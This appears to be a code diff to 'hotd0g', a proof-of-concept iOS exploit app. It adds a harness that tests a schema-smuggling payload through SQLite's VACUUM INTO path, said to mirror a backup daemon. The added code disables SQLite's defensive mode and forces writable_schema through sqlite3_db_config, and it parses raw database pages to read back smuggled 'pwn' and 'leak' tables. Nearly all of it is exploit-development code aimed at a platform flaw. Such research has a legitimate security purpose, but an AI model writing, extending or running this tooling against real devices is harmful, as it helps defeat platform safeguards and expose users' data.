@@ -8,7 +8,7 @@
  
  /// Captures the shim's logger block into an observable string for the UI.
  final class Console: ObservableObject {
-@@ -56,6 +57,16 @@ struct ContentView: View {
+@@ -56,6 +57,16 @@
                      Button("Show app identity (unentitled)") { showIdentity() }
                  }
  
@@ -25,7 +25,7 @@
                  Section("Log") {
                      ScrollViewReader { proxy in
                          ScrollView {
-@@ -71,7 +82,10 @@ struct ContentView: View {
+@@ -71,7 +82,10 @@
                              withAnimation { proxy.scrollTo("bottom", anchor: .bottom) }
                          }
                      }
@@ -37,7 +37,7 @@
                  }
              }
              .navigationTitle("hotd0g")
-@@ -110,6 +124,99 @@ struct ContentView: View {
+@@ -110,6 +124,102 @@
          console.append("identity: bundle=\(r["bundleID"] ?? "?") os=\(r["os"] ?? "?") build=\(r["build"] ?? "?") uid=\(r["uid"] ?? "?")")
      }
  
@@ -125,7 +125,10 @@
 +        console.append("test vac: file=\(p)")
 +        console.append("test vac: open ok=\(r.bool("ok")) rc=\(r["openRc"] ?? "?") err=\(r["error"] ?? "-")")
 +        console.append("test vac: VACUUM rc=\(r["vacuumRc"] ?? "?") err=\(r["vacuumErr"] ?? "-")")
++        console.append("test vac: ws rc=\(r["wsRc"] ?? "?") err=\(r["wsErr"] ?? "-")")
++        console.append("test vac: cfg=\(r["cfg"] ?? "-") read=\(r["read"] ?? "-")")
 +        console.append("test vac: pwn=\(r["pwn"] ?? "?")")
++        console.append("test vac: pwnRaw=\(r["pwnRaw"] ?? "-")")
 +        console.append("test vac: leak=\(r["leak"] ?? "?")")
 +    }
 +    // END benign-smuggle test
@@ -137,7 +140,7 @@
      /// Prove the reach: resolve the path, then list it, read one file, and show the
      /// write capability via access(W_OK) / the issued token class — never a destructive write.
      private func report(route: String, grant: [AnyHashable: Any], resolvedKey: String) {
-@@ -151,3 +258,409 @@ private extension Dictionary where Key == AnyHashable {
+@@ -151,3 +261,409 @@
      func str(_ k: String) -> String { self[k] as? String ?? "" }
      func bool(_ k: String) -> Bool { self[k] as? Bool ?? false }
  }
@@ -549,7 +552,7 @@
 +// END benign-smuggle test
 --- a/poc/hotd0g/Hotd0gShim.h
 +++ b/poc/hotd0g/Hotd0gShim.h
-@@ -36,6 +36,8 @@ NSDictionary *hd_grant(NSString *path);         // the bug: resolve a caller boo
+@@ -36,6 +36,8 @@
  NSDictionary *hd_status(NSString *path);
  NSDictionary *hd_list(NSString *path);
  NSDictionary *hd_read(NSString *path, unsigned long long offset, unsigned long long maxBytes);
@@ -560,7 +563,7 @@
  
 --- a/poc/hotd0g/Hotd0gShim.m
 +++ b/poc/hotd0g/Hotd0gShim.m
-@@ -1300,3 +1300,145 @@ NSDictionary *hd_photos_grant(NSString *path) {
+@@ -1300,3 +1300,500 @@
  }
  
  
@@ -595,11 +598,21 @@
 +// Run VACUUM on a test DB and read back the smuggled results — the same sqlite
 +// path backupd uses (open READONLY, "VACUUM main INTO <path>.vacuum"), executed
 +// in-app so payloads can be iterated without a Windows backup cycle. The source
-+// DB is not modified. The output copy is reopened with writable_schema=ON (a
-+// normal open fails on the duplicate pwn names: "malformed database schema
++// DB is not modified. The output copy is reopened and read with writable_schema
++// (a normal open fails on the duplicate pwn names: "malformed database schema
 +// (pwn) - table pwn already exists", checked in lab with SQLite 3.54) and is
 +// deleted after reading. System libsqlite3 is dlopen'd (no link-time change,
 +// same pattern as the dlopen probes above). The crash oracle is never opened.
++//
++// iOS 27.3 (24/12/2026): the READONLY + VACUUM INTO runner still printed the
++// malformed-schema error on device. Lab repro (SQLite 3.54.0, SQLITE_Defensive
++// ON): exactly the same lines. Darwin's libsqlite3 enables defensive mode by
++// default for app connections and since SQLite 3.44 PRAGMA writable_schema=ON is
++// silently ignored. Fix: sqlite3_db_config(db, 1010 /*DEFENSIVE*/, 0, NULL) then
++// 1011 /*WRITABLE_SCHEMA*/ = 1 (WriteSchema|NoSchemaError). If SQLite still
++// refuses, the VACUUM output pages are read directly (hd_vac_raw_table below,
++// libc only). The result carries cfg (defensive before->after, ws) and read
++// (sqlite | raw-pages).
 +static void *g_vac_hs = NULL;
 +static int (*g_vac_open)(const char *, void **, int, const char *);
 +static int (*g_vac_exec)(void *, const char *, int (*)(void *, int, char **, char **), void *, char **);
@@ -608,9 +621,77 @@
 +static void (*g_vac_freetable)(char **);
 +static void (*g_vac_free)(void *);
 +static const char *(*g_vac_errmsg)(void *);
++static int (*g_vac_dbconfig)(void *, int, ...);  /* variadic: arm64 ABI */
 +
 +static int hd_vac_dummy_cb(void *a, int b, char **c, char **d) {
 +    (void)a; (void)b; (void)c; (void)d; return 0;
++}
++
++// --- raw reader (IA 3, 2af0f95): parse the pwn table's leaf page straight from
++// bytes. On iOS 27.3 PRAGMA writable_schema=ON alone was ignored (connections
++// run in SQLITE_Defensive mode; see hd_vac_dbconfig above), so this reader gives
++// an independent pwnRaw value without SQLite. The output file is plain SQLite:
++// parse page 4 (victim=2, junk=3, pwn=4 for this payload) as a table-leaf btree
++// and pull out the text cells.
++static uint64_t hd_vac_varint(const uint8_t *p, int *adv) {
++    uint64_t v = 0;
++    for (int i = 0; i < 9; i++) {
++        uint8_t x = p[i];
++        if (i == 8) { v = (v << 8) | x; *adv = 9; return v; }
++        v = (v << 7) | (x & 0x7F);
++        if (!(x & 0x80)) { *adv = i + 1; return v; }
++    }
++    return v;
++}
++
++static NSString *hd_vac_raw_pwn(NSString *path) {
++    NSData *d = [NSData dataWithContentsOfFile:path];
++    if (!d || d.length < 4096) return @"raw: file read fail";
++    const uint8_t *b = (const uint8_t *)d.bytes;
++    long len = (long)d.length;
++    int ps = (b[16] << 8) | b[17];
++    if (ps == 1) ps = 65536;
++    if (ps < 512 || ps > 65536) return @"raw: bad page size";
++    int pageNo = 4;  // pwn rootpage for this payload
++    if ((long)pageNo * ps > len) return @"raw: page4 out of range";
++    const uint8_t *pg = b + ((long)pageNo - 1) * ps;
++    if (pg[0] != 0x0D) return [NSString stringWithFormat:@"raw: page type 0x%02X (want 0x0D)", pg[0]];
++    int cells = (pg[3] << 8) | pg[4];
++    NSMutableArray *texts = [NSMutableArray array];
++    for (int i = 0; i < cells && i < 64; i++) {
++        int coff = (pg[8 + 2 * i] << 8) | pg[8 + 2 * i + 1];
++        if (coff <= 0 || coff + 3 >= ps) continue;
++        const uint8_t *c = pg + coff;
++        int a1 = 0; uint64_t plen = hd_vac_varint(c, &a1);
++        int a2 = 0; hd_vac_varint(c + a1, &a2);
++        const uint8_t *rec = c + a1 + a2;
++        if (plen < 2 || (long)(a1 + a2 + plen) > ps - coff) continue;
++        int rpos = 0; uint64_t hsz = hd_vac_varint(rec, &rpos);
++        if (hsz < (uint64_t)rpos || hsz > plen) continue;
++        uint64_t tpos = (uint64_t)rpos;
++        uint64_t types[32]; int ntypes = 0;
++        while (tpos < hsz && ntypes < 32) {
++            int adv = 0; uint64_t t = hd_vac_varint(rec + tpos, &adv);
++            tpos += adv; types[ntypes++] = t;
++        }
++        uint64_t vpos = hsz;
++        for (int t = 0; t < ntypes; t++) {
++            uint64_t st = types[t];
++            if (st >= 13 && (st & 1)) {
++                uint64_t n = (st - 13) / 2;
++                if (vpos + n <= plen && vpos + n <= (uint64_t)ps) {
++                    NSString *s = [[NSString alloc] initWithBytes:rec + vpos length:(NSUInteger)n encoding:NSUTF8StringEncoding];
++                    if (s) [texts addObject:s];
++                }
++                vpos += n;
++            } else if (st >= 12 && !(st & 1)) { vpos += (st - 12) / 2; }
++            else if (st == 0) { }
++            else if (st >= 1 && st <= 6) { static const int sz[] = {0,1,2,3,4,6,8}; vpos += sz[st]; }
++            else if (st == 7) { vpos += 8; }
++            else if (st == 8 || st == 9) { }
++        }
++    }
++    return texts.count ? [texts componentsJoinedByString:@" | "] : @"raw: no text cells";
 +}
 +
 +static NSString *hd_vac_read(void *db, const char *sql) {
@@ -634,6 +715,238 @@
 +    return rows.count ? [rows componentsJoinedByString:@" | "] : @"(0 rows)";
 +}
 +
++#pragma mark - raw page reader (fallback when SQLite refuses the output schema)
++
++// Minimal read-only SQLite b-tree reader, libc only: returns the first column
++// of table zTab in the database file zPath, rows joined by " | " (malloc'ed,
++// caller frees), or NULL if the table is not found. Handles the small VACUUM
++// output copies made here (leaf/interior table pages, local payloads).
++static int hd_vraw_varint(const unsigned char *b, size_t n, size_t *o, unsigned long long *v) {
++    unsigned long long x = 0;
++    for (int i = 0; i < 8; i++) {
++        if (*o + (size_t)i >= n) return 0;
++        unsigned char c = b[*o + (size_t)i];
++        x = (x << 7) | (unsigned long long)(c & 0x7f);
++        if (!(c & 0x80)) { *o += (size_t)i + 1; *v = x; return 1; }
++    }
++    if (*o + 8 >= n) return 0;
++    x = (x << 8) | (unsigned long long)b[*o + 8];
++    *o += 9; *v = x; return 1;
++}
++
++static size_t hd_vraw_len(unsigned long long t) {
++    switch (t) {
++        case 0: case 8: case 9: return 0;
++        case 1: return 1; case 2: return 2; case 3: return 3; case 4: return 4;
++        case 5: return 6; case 6: case 7: return 8;
++        default: break;
++    }
++    if (t >= 12) return (size_t)((t - 12) / 2);
++    return 0;
++}
++
++typedef struct { unsigned long long t[8]; int nt; size_t data; } HdVRec;
++
++static int hd_vraw_rec(const unsigned char *b, size_t n, size_t off, HdVRec *r) {
++    size_t o = off, start = off; unsigned long long hsz;
++    if (!hd_vraw_varint(b, n, &o, &hsz)) return 0;
++    if (hsz < 1 || start + (size_t)hsz > n) return 0;
++    size_t hdr_end = start + (size_t)hsz, p = o;
++    r->nt = 0;
++    while (p < hdr_end) {
++        unsigned long long t;
++        if (!hd_vraw_varint(b, n, &p, &t)) return 0;
++        if (r->nt >= 8 || t == 10 || t == 11) return 0;
++        r->t[r->nt++] = t;
++    }
++    if (p != hdr_end) return 0;
++    r->data = hdr_end;
++    size_t q = hdr_end;
++    for (int i = 0; i < r->nt; i++) q += hd_vraw_len(r->t[i]);
++    if (q > n) return 0;
++    return 1;
++}
++
++static int hd_vraw_col(const HdVRec *r, int k, size_t *off, size_t *len) {
++    if (k < 0 || k >= r->nt) return 0;
++    size_t p = r->data;
++    for (int i = 0; i < k; i++) p += hd_vraw_len(r->t[i]);
++    *off = p; *len = hd_vraw_len(r->t[k]);
++    return 1;
++}
++
++static int hd_vraw_text(const unsigned char *b, size_t n, const HdVRec *r, int k, char *out, size_t outsz) {
++    size_t o, l;
++    unsigned long long t = (k >= 0 && k < r->nt) ? r->t[k] : 0;
++    if (!(t >= 13 && (t & 1))) return 0;
++    if (!hd_vraw_col(r, k, &o, &l) || o + l > n || l + 1 > outsz) return 0;
++    memcpy(out, b + o, l); out[l] = 0;
++    return 1;
++}
++
++static int hd_vraw_int(const unsigned char *b, size_t n, const HdVRec *r, int k, long long *val) {
++    size_t o, l;
++    if (k < 0 || k >= r->nt) return 0;
++    unsigned long long t = r->t[k];
++    if (t == 8) { *val = 0; return 1; }
++    if (t == 9) { *val = 1; return 1; }
++    if (t < 1 || t > 6) return 0;
++    if (!hd_vraw_col(r, k, &o, &l) || o + l > n) return 0;
++    unsigned long long u = (b[o] & 0x80) ? ~0ULL : 0ULL;
++    for (size_t i = 0; i < l; i++) u = (u << 8) | (unsigned long long)b[o + i];
++    *val = (long long)u;
++    return 1;
++}
++
++typedef struct { char *s; size_t len, cap; int rows; } HdVOut;
++
++static int hd_vout_add(HdVOut *o, const char *s, size_t n) {
++    if (o->len + n + 4 > o->cap) {
++        size_t nc = o->cap ? o->cap * 2 : 256;
++        while (nc < o->len + n + 4) nc *= 2;
++        char *ns = realloc(o->s, nc);
++        if (!ns) return 0;
++        o->s = ns; o->cap = nc;
++    }
++    if (o->rows) { memcpy(o->s + o->len, " | ", 3); o->len += 3; }
++    memcpy(o->s + o->len, s, n); o->len += n;
++    o->s[o->len] = 0; o->rows++;
++    return 1;
++}
++
++static int hd_vout_row(const unsigned char *b, size_t n, const HdVRec *r, HdVOut *o) {
++    if (r->nt < 1) return 1;
++    unsigned long long t = r->t[0];
++    if (t == 0) return hd_vout_add(o, "NULL", 4);
++    if (t == 8) return hd_vout_add(o, "0", 1);
++    if (t == 9) return hd_vout_add(o, "1", 1);
++    if (t >= 1 && t <= 6) {
++        long long v; char tmp[32];
++        if (!hd_vraw_int(b, n, r, 0, &v)) return 0;
++        snprintf(tmp, sizeof(tmp), "%lld", v);
++        return hd_vout_add(o, tmp, strlen(tmp));
++    }
++    size_t off, len;
++    if (!hd_vraw_col(r, 0, &off, &len) || off + len > n) return 0;
++    if (t >= 13 && (t & 1)) return hd_vout_add(o, (const char *)(b + off), len);
++    return hd_vout_add(o, "(blob)", 6);
++}
++
++static int hd_vraw_page(const unsigned char *f, size_t n, size_t ps, unsigned int pgno, int depth, HdVOut *o) {
++    if (pgno == 0 || depth > 8) return 0;
++    size_t base = (size_t)(pgno - 1) * ps;
++    if (ps < 512 || base + ps > n) return 0;
++    const unsigned char *b = f + base;
++    size_t hdr = (pgno == 1) ? 100 : 0;
++    unsigned char typ = b[hdr];
++    unsigned int nc = ((unsigned int)b[hdr + 3] << 8) | b[hdr + 4];
++    if (hdr + 8 + 2 * (size_t)nc > ps) return 0;
++    if (typ == 0x0D) {
++        for (unsigned int i = 0; i < nc; i++) {
++            unsigned int cp = ((unsigned int)b[hdr + 8 + 2 * i] << 8) | b[hdr + 9 + 2 * i];
++            if (cp >= ps) continue;
++            size_t p = cp; unsigned long long pl, rid;
++            if (!hd_vraw_varint(b, ps, &p, &pl) || !hd_vraw_varint(b, ps, &p, &rid)) continue;
++            HdVRec r;
++            if (p < ps && hd_vraw_rec(b, ps, p, &r)) hd_vout_row(b, ps, &r, o);
++        }
++        return 1;
++    }
++    if (typ == 0x05) {
++        int ok = 0;
++        for (unsigned int i = 0; i < nc; i++) {
++            unsigned int cp = ((unsigned int)b[hdr + 8 + 2 * i] << 8) | b[hdr + 9 + 2 * i];
++            if (cp + 4 > ps) continue;
++            unsigned int child = ((unsigned int)b[cp] << 24) | ((unsigned int)b[cp + 1] << 16) |
++                                 ((unsigned int)b[cp + 2] << 8) | b[cp + 3];
++            if (hd_vraw_page(f, n, ps, child, depth + 1, o)) ok = 1;
++        }
++        size_t rp = hdr + 8 + 2 * (size_t)nc;
++        unsigned int right = ((unsigned int)b[rp] << 24) | ((unsigned int)b[rp + 1] << 16) |
++                             ((unsigned int)b[rp + 2] << 8) | b[rp + 3];
++        if (hd_vraw_page(f, n, ps, right, depth + 1, o)) ok = 1;
++        return ok;
++    }
++    return 0;
++}
++
++static unsigned int hd_vraw_schema_page(const unsigned char *f, size_t n, size_t ps, unsigned int pgno, int depth, const char *zTab) {
++    if (pgno == 0 || depth > 8) return 0;
++    size_t base = (size_t)(pgno - 1) * ps;
++    if (ps < 512 || base + ps > n) return 0;
++    const unsigned char *b = f + base;
++    size_t hdr = (pgno == 1) ? 100 : 0;
++    unsigned char typ = b[hdr];
++    unsigned int nc = ((unsigned int)b[hdr + 3] << 8) | b[hdr + 4];
++    if (hdr + 8 + 2 * (size_t)nc > ps) return 0;
++    if (typ == 0x0D) {
++        for (unsigned int i = 0; i < nc; i++) {
++            unsigned int cp = ((unsigned int)b[hdr + 8 + 2 * i] << 8) | b[hdr + 9 + 2 * i];
++            if (cp >= ps) continue;
++            size_t p = cp; unsigned long long pl, rid;
++            if (!hd_vraw_varint(b, ps, &p, &pl) || !hd_vraw_varint(b, ps, &p, &rid)) continue;
++            HdVRec r; char ty[16], name[128];
++            if (p >= ps || !hd_vraw_rec(b, ps, p, &r) || r.nt < 4) continue;
++            if (!hd_vraw_text(b, ps, &r, 0, ty, sizeof(ty))) continue;
++            if (strcmp(ty, "table") != 0) continue;
++            if (!hd_vraw_text(b, ps, &r, 1, name, sizeof(name))) continue;
++            if (strcmp(name, zTab) != 0) continue;
++            long long root = 0;
++            if (hd_vraw_int(b, ps, &r, 3, &root) && root > 0) return (unsigned int)root;
++        }
++        return 0;
++    }
++    if (typ == 0x05) {
++        for (unsigned int i = 0; i < nc; i++) {
++            unsigned int cp = ((unsigned int)b[hdr + 8 + 2 * i] << 8) | b[hdr + 9 + 2 * i];
++            if (cp + 4 > ps) continue;
++            unsigned int child = ((unsigned int)b[cp] << 24) | ((unsigned int)b[cp + 1] << 16) |
++                                 ((unsigned int)b[cp + 2] << 8) | b[cp + 3];
++            unsigned int root = hd_vraw_schema_page(f, n, ps, child, depth + 1, zTab);
++            if (root) return root;
++        }
++        size_t rp = hdr + 8 + 2 * (size_t)nc;
++        unsigned int right = ((unsigned int)b[rp] << 24) | ((unsigned int)b[rp + 1] << 16) |
++                             ((unsigned int)b[rp + 2] << 8) | b[rp + 3];
++        return hd_vraw_schema_page(f, n, ps, right, depth + 1, zTab);
++    }
++    return 0;
++}
++
++static char *hd_vac_raw_table(const char *path, const char *zTab) {
++    int fd = open(path, O_RDONLY);
++    if (fd < 0) return NULL;
++    struct stat st;
++    if (fstat(fd, &st) != 0 || st.st_size < 512 || st.st_size > (off_t)(64 * 1024 * 1024)) { close(fd); return NULL; }
++    size_t n = (size_t)st.st_size;
++    unsigned char *f = (unsigned char *)malloc(n);
++    if (!f) { close(fd); return NULL; }
++    size_t got = 0;
++    while (got < n) {
++        ssize_t k = read(fd, f + got, n - got);
++        if (k <= 0) break;
++        got += (size_t)k;
++    }
++    close(fd);
++    char *result = NULL;
++    if (got == n && n >= 100 && memcmp(f, "SQLite format 3\0", 16) == 0) {
++        size_t ps = ((size_t)f[16] << 8) | f[17];
++        if (ps == 1) ps = 65536;
++        if (ps >= 512 && ps <= 65536 && (ps & (ps - 1)) == 0 && n >= ps) {
++            unsigned int root = hd_vraw_schema_page(f, n, ps, 1, 0, zTab);
++            if (root) {
++                HdVOut o; memset(&o, 0, sizeof(o));
++                if (hd_vraw_page(f, n, ps, root, 0, &o)) {
++                    if (o.s) result = o.s;
++                    else result = strdup("(0 rows)");
++                } else free(o.s);
++            }
++        }
++    }
++    free(f);
++    return result;
++}
++
 +NSDictionary *hd_vacuum_test(NSString *path) {
 +    const char *p = path ? path.fileSystemRepresentation : NULL;
 +    if (!p) return @{ @"ok": @NO, @"error": @"null path" };
@@ -647,6 +960,7 @@
 +            g_vac_freetable = (void (*)(char **))dlsym(g_vac_hs, "sqlite3_free_table");
 +            g_vac_free = (void (*)(void *))dlsym(g_vac_hs, "sqlite3_free");
 +            g_vac_errmsg = (const char *(*)(void *))dlsym(g_vac_hs, "sqlite3_errmsg");
++            g_vac_dbconfig = (int (*)(void *, int, ...))dlsym(g_vac_hs, "sqlite3_db_config");
 +        }
 +    }
 +    if (!g_vac_hs || !g_vac_open || !g_vac_exec || !g_vac_close || !g_vac_gettable || !g_vac_freetable || !g_vac_free || !g_vac_errmsg)
@@ -678,15 +992,52 @@
 +
 +    NSString *pwn = @"-";
 +    NSString *leak = @"-";
++    NSString *reader = @"-";
++    NSString *cfg = @"no sqlite3_db_config";
++    int wsrc = -1;
++    NSString *wsMsg = @"n/a";
 +    struct stat st;
 +    if (rc == 0 && stat(op, &st) == 0 && st.st_size > 0) {
 +        void *db2 = NULL;
 +        int rc2 = g_vac_open(op, &db2, 2 /* SQLITE_OPEN_READWRITE */, NULL);
 +        if (rc2 == 0 && db2) {
-+            g_vac_exec(db2, "PRAGMA writable_schema=ON", hd_vac_dummy_cb, NULL, NULL);
++            /* iOS 27.3: Apple's libsqlite3 turns SQLITE_Defensive on by default for
++            ** app connections (Darwin behaviour for recent SDKs). Since SQLite 3.44 a
++            ** defensive connection silently ignores PRAGMA writable_schema=ON, so the
++            ** output schema could not be read ("malformed database schema (pwn) - table
++            ** pwn already exists", device 24/12). Clear defensive and set
++            ** WriteSchema|NoSchemaError directly through sqlite3_db_config (ops 1010 /
++            ** 1011 use the generic flag path in Apple's 3.54.0 fork too). */
++            if (g_vac_dbconfig) {
++                int defB = -1, defA = -1, wsOn = -1;
++                g_vac_dbconfig(db2, 1010, -1, &defB);   /* read SQLITE_Defensive */
++                g_vac_dbconfig(db2, 1010, 0, &defA);    /* defensive OFF */
++                g_vac_dbconfig(db2, 1011, 1, &wsOn);    /* writable_schema ON */
++                cfg = [NSString stringWithFormat:@"def %d->%d ws=%d", defB, defA, wsOn];
++            }
++            char *wserr = NULL;
++            wsrc = g_vac_exec(db2, "PRAGMA writable_schema=ON", hd_vac_dummy_cb, NULL, &wserr);
++            if (wserr) {
++                wsMsg = [NSString stringWithUTF8String:wserr] ?: @"?";
++                g_vac_free(wserr);
++            } else {
++                wsMsg = @"-";
++            }
 +            pwn = hd_vac_read(db2, "SELECT v FROM pwn ORDER BY rowid");
 +            leak = hd_vac_read(db2, "SELECT v FROM leak ORDER BY rowid");
 +            g_vac_close(db2);
++            if ([pwn hasPrefix:@"error:"]) {
++                /* SQLite still refused the output schema: read the pages directly. */
++                char *rp = hd_vac_raw_table(op, "pwn");
++                char *rl = hd_vac_raw_table(op, "leak");
++                pwn = rp ? ([NSString stringWithUTF8String:rp] ?: @"?") : @"error: no table pwn";
++                leak = rl ? ([NSString stringWithUTF8String:rl] ?: @"?") : @"error: no such table: leak";
++                free(rp);
++                free(rl);
++                reader = @"raw-pages";
++            } else {
++                reader = @"sqlite";
++            }
 +        } else {
 +            if (db2) g_vac_close(db2);
 +            pwn = @"open of VACUUM output failed";
@@ -696,12 +1047,19 @@
 +        pwn = @"no VACUUM output file";
 +        leak = pwn;
 +    }
++    NSString *pwnRaw = @"-";
++    if (rc == 0) pwnRaw = hd_vac_raw_pwn(out);
 +    unlink(op);
 +    return @{
 +        @"ok": @(rc == 0),
 +        @"openRc": @0,
 +        @"vacuumRc": @(rc),
 +        @"vacuumErr": vErr,
++        @"wsRc": @(wsrc),
++        @"wsErr": wsMsg ?: @"-",
++        @"pwnRaw": pwnRaw ?: @"-",
++        @"cfg": cfg ?: @"-",
++        @"read": reader ?: @"-",
 +        @"pwn": pwn ?: @"?",
 +        @"leak": leak ?: @"?",
 +    };
